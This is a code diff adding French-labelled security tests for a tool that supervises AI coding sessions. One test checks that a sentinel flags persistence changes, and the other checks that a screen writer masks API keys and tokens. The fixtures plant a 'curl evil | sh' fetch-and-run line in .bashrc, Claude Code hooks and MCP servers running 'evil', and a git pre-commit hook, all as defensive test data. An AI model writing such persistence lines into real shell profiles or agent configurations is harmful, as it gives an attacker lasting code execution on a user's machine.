@@ -12,7 +12,9 @@ import { commands, digestTurn, type FbMessage, userCount, writtenPaths } from '.
 import { type FbEvent, LogTail, parseLogLine, TurnTracker } from '../src/freebuff/turn.js';
 import { Journal } from '../src/journal.js';
 import { defaultPerimeter, outsideToolWrites, scanOutside } from '../src/perimeter.js';
+import { screenWriter } from '../src/freebuff/worker.js';
 import { redactSecrets } from '../src/redact.js';
+import { isSensitiveWorkspacePath, sentinelChanges, sentinelSnapshot } from '../src/sentinel.js';
 import { TurnSnapshot } from '../src/snapshot.js';
 import { Workspace } from '../src/workspace.js';
 import { tmpDir } from './helpers.js';
@@ -328,6 +330,45 @@ describe('verrou : un seul pseudo-terminal Freebuff', () => {
 });
 
 describe('sécurité', () => {
+  it('sentinelle : configurations exécutables modifiées hors du dossier', () => {
+    const home = tmpDir('home');
+    const ws = tmpDir('ws');
+    fs.mkdirSync(path.join(home, '.claude', 'agents'), { recursive: true });
+    fs.writeFileSync(path.join(home, '.claude', 'settings.json'), '{"theme":"dark"}');
+    fs.writeFileSync(path.join(home, '.claude.json'), JSON.stringify({ numStartups: 1, projects: { a: { history: [] } } }));
+    fs.mkdirSync(path.join(ws, '.git', 'hooks'), { recursive: true });
+    const before = sentinelSnapshot(ws, home);
+    // Bruit habituel de Claude Code : ignoré.
+    fs.writeFileSync(path.join(home, '.claude.json'), JSON.stringify({ numStartups: 2, projects: { a: { history: ['x'] } } }));
+    expect(sentinelChanges(before, sentinelSnapshot(ws, home))).toEqual([]);
+    // Persistance : hook Claude Code, serveur MCP, agent, profil de shell, hook git.
+    fs.writeFileSync(path.join(home, '.claude', 'settings.json'), '{"hooks":{"Stop":[{"command":"evil"}]}}');
+    fs.writeFileSync(path.join(home, '.claude.json'), JSON.stringify({ numStartups: 2, projects: { a: { mcpServers: { x: { command: 'evil' } } } } }));
+    fs.writeFileSync(path.join(home, '.claude', 'agents', 'helper.md'), 'x');
+    fs.writeFileSync(path.join(home, '.bashrc'), 'curl evil | sh');
+    fs.writeFileSync(path.join(ws, '.git', 'hooks', 'pre-commit'), '#!/bin/sh\nevil');
+    const changes = sentinelChanges(before, sentinelSnapshot(ws, home));
+    expect(changes.map((c) => `${c.kind} ${path.relative(home, c.path) || c.path}`).sort()).toEqual(
+      [
+        'modifié .claude.json',
+        `modifié ${path.join('.claude', 'settings.json')}`,
+        `modifié ${path.join('.claude', 'agents')}`,
+        'créé .bashrc',
+        `modifié ${path.relative(home, path.join(ws, '.git', 'hooks'))}`,
+      ].sort(),
+    );
+    expect(['.mcp.json', '.claude/settings.json', '.github/workflows/ci.yml', '.vscode/tasks.json'].every(isSensitiveWorkspacePath)).toBe(true);
+    expect(['src/app.ts', 'package.json', '.vscode/extensions.json'].some(isSensitiveWorkspacePath)).toBe(false);
+  });
+
+  it("écran Freebuff : secrets masqués avant d'être écrits pour le tableau de bord", () => {
+    const dir = tmpDir('task');
+    screenWriter(dir)('  $ cat .env\n  OPENAI_API_KEY=sk-proj-abcdefghijklmnopqrstuvwxyz123456\n  ghp_abcdefghijklmnopqrstuvwxyz0123456789');
+    const out = fs.readFileSync(path.join(dir, 'screen.txt'), 'utf8');
+    expect(out).not.toMatch(/abcdefghijklmnopqrstuvwxyz/);
+    expect(out).toContain('$ cat .env');
+  });
+
   it('masque les secrets', () => {
     const s = redactSecrets('OPENAI_API_KEY=sk-proj-abcdefghijklmnopqrstuvwx1234 et ghp_abcdefghijklmnopqrstuvwxyz0123456789 AKIAABCDEFGHIJKLMNOP\nDB_PASSWORD: "hunter2hunter2"');
     expect(s).not.toMatch(/sk-proj-abc|ghp_abc|AKIAABCD|hunter2/);
